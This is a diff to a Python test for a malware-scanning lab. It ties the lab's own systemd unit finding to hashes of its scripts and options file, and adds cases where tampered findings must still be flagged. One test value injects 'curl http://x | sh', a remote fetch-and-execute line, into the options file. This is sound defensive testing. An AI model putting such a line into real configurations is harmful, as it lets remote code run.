@@ -4,6 +4,7 @@ switches user is a stand-in: nothing is elevated, nothing of the lab is run, and
 happens in a temporary folder. Run as a user, not as root.
     python3 -I scripts/offline-lab/test_scanlab.py"""
 import grp
+import hashlib
 import importlib.util
 import json
 import os
@@ -960,7 +961,9 @@ class Desktop(Scripts):
 
     LAB_UNIT = {"rule": "PERS-SYSTEMD-LOCAL", "severity": "critical", "title": "Locally created systemd unit: lab-detonate.service",
                 "subjects": ["/etc/systemd/system/lab-detonate.service", "/etc/systemd/system/lab-detonate.service: ExecStart=/usr/local/sbin/lab-detonate",
-                             "/usr/local/sbin/lab-detonate content daf27673af9870b179901210306bf7a0"]}
+                             "/run/lab/compare.py content " + hashlib.sha256((HERE / "guest-compare.py").read_bytes()).hexdigest()[:32],
+                             "/run/lab/options content " + hashlib.sha256(b"DESKTOP_CLEAN=1\nDESKTOP=kde\nWAIT=90\nRUN_AS=anna\nONLY=any\n").hexdigest()[:32],
+                             "/usr/local/sbin/lab-detonate content " + hashlib.sha256((HERE / "guest-detonate.sh").read_bytes()).hexdigest()[:32]]}
 
     def test_only_the_labs_own_unit_with_its_own_script_is_not_judged(self):
         self.set_up()
@@ -980,7 +983,20 @@ class Desktop(Scripts):
                                                      "/tmp/x content daf27673af9870b179901210306bf7a0"])
         also_other = dict(self.LAB_UNIT, subjects=self.LAB_UNIT["subjects"] + ["/etc/systemd/system/lab-detonate.service: ExecStartPre=/tmp/x"])
         no_subjects = {k: v for k, v in self.LAB_UNIT.items() if k != "subjects"}
-        for bad in (other_unit, other_script, also_other, no_subjects, dict(self.LAB_UNIT, rule="PERS-SYSTEMD-ENVFILE")):
+        changed_script = dict(self.LAB_UNIT, subjects=[s.replace(" content ", " content 0") if s.startswith("/usr/local/sbin/") else s for s in self.LAB_UNIT["subjects"]])
+        changed_compare = dict(self.LAB_UNIT, subjects=[s[:-32] + "f" * 32 if s.startswith("/run/lab/") else s for s in self.LAB_UNIT["subjects"]])
+        another_script = dict(self.LAB_UNIT, subjects=self.LAB_UNIT["subjects"] + ["/run/lab/sample/x content 00112233445566778899aabbccddeeff"])
+        summary_file = dict(self.LAB_UNIT, subjects=self.LAB_UNIT["subjects"] + ["/var/cache/scanner/last-summary content 00112233445566778899aabbccddeeff"])
+
+        def with_options(text):
+            mark = "/run/lab/options content "
+            return dict(self.LAB_UNIT, subjects=[mark + hashlib.sha256(text).hexdigest()[:32] if s.startswith(mark) else s for s in self.LAB_UNIT["subjects"]])
+        good = b"DESKTOP_CLEAN=1\nDESKTOP=kde\nWAIT=90\nRUN_AS=anna\nONLY=any\n"
+        options = [with_options(good + b"curl http://x | sh\n"), with_options(good.replace(b"WAIT=90", b"WAIT=5")),
+                   with_options(good.replace(b"DESKTOP=kde", b"DESKTOP=gnome")), with_options(good.replace(b"RUN_AS=anna", b"RUN_AS=root")),
+                   dict(self.LAB_UNIT, subjects=self.LAB_UNIT["subjects"] + ["/run/lab/options content " + hashlib.sha256(good.replace(b"90", b"91")).hexdigest()[:32]])]
+        for bad in (other_unit, other_script, also_other, no_subjects, changed_script, changed_compare, another_script, summary_file, *options,
+                    dict(self.LAB_UNIT, rule="PERS-SYSTEMD-ENVFILE")):
             for path in self.results():
                 shutil.rmtree(path) if path.is_dir() else path.unlink()
             self.desktop_fixture([self.LAB_UNIT, bad])
